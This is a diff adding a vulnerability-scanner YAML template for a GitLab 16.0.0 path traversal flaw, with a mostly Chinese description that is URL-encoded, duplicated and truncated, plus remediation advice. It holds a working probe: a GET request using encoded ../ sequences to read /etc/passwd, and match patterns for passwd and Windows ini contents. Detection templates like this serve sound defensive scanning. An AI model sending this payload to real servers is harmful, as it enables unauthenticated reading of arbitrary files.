@@ -1,0 +1,119 @@
+Id:
+VulnIde: 'vuln-Tss-6910'
+Name: 'G8-1GitLab-目录遍历'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/group1/group2/group3/group4/group5/group6/group7/group8/group9/123/uploads/dde0c86647fa452e76b94c9588d7fcbb/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】G8-1GitLab-目录遍历
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EG8-1GitLab-目录遍历%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3EGitLab 存在目录遍历漏洞，当嵌套在至少五个组中的公共项目中存在附件时，未经身份验证的恶意用户可以利用该漏洞读取服务器上的任意文件。%3C/p%3E
+  %3Ch3%3E影响版本：%3C/h3%3E
+  %3Cp%3EGitLab CE 16.0.0%3C!-- raw HTML omitted --%3EGitLab EE 16.0.0%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970978469736.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# 本地搭建%3C/h3%3E
+  %3Cp%3EDocker搭建GitLab CE 16.0.0%3C!-- raw HTML omitted --%3E拉取镜像%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker pull gitlab/gitlab-ce:16.0.0-ce.0
+  %3C/pre%3E
+  %3Cp%3E创建并开启容器%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker run -p 80:80 -d gitlab/gitlab-ce:16.0.0-ce.0
+  %3C/pre%3E
+  %3Cp%3E查看root密码%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker exec -it 容器id /bin/bash
+  cat /etc/gitlab/initial_root_password
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970979994451.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3E前提条件：%3C!-- raw HTML omitted --%3E需要一个至少嵌套五层以上可公开访问到的group项目 而且存在附件(issus 评论 等)%3C!-- raw HTML omitted --%3E或普通用户权限 手动创建 多层group和项目%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/17259709
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-16961）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116961
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970978469736.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970979994451.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970979134726.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: G8-1GitLab-目录遍历
+    Description: |
+      【语料描述】G8-1GitLab-目录遍历
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EG8-1GitLab-目录遍历%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3EGitLab 存在目录遍历漏洞，当嵌套在至少五个组中的公共项目中存在附件时，未经身份验证的恶意用户可以利用该漏洞读取服务器上的任意文件。%3C/p%3E
+      %3Ch3%3E影响版本：%3C/h3%3E
+      %3Cp%3EGitLab CE 16.0.0%3C!-- raw HTML omitted --%3EGitLab EE 16.0.0%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970978469736.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# 本地搭建%3C/h3%3E
+      %3Cp%3EDocker搭建GitLab CE 16.0.0%3C!-- raw HTML omitted --%3E拉取镜像%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker pull gitlab/gitlab-ce:16.0.0-ce.0
+      %3C/pre%3E
+      %3Cp%3E创建并开启容器%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker run -p 80:80 -d gitlab/gitlab-ce:16.0.0-ce.0
+      %3C/pre%3E
+      %3Cp%3E查看root密码%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker exec -it 容器id /bin/bash
+      cat /etc/gitlab/initial_root_password
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970979994451.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3E前提条件：%3C!-- raw HTML omitted --%3E需要一个至少嵌套五层以上可公开访问到的group项目 而且存在附件(issus 评论 等)%3C!-- raw HTML omitted --%3E或普通用户权限 手动创建 多层group和项目%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/17259709
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-16961）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-16961)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-16961). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
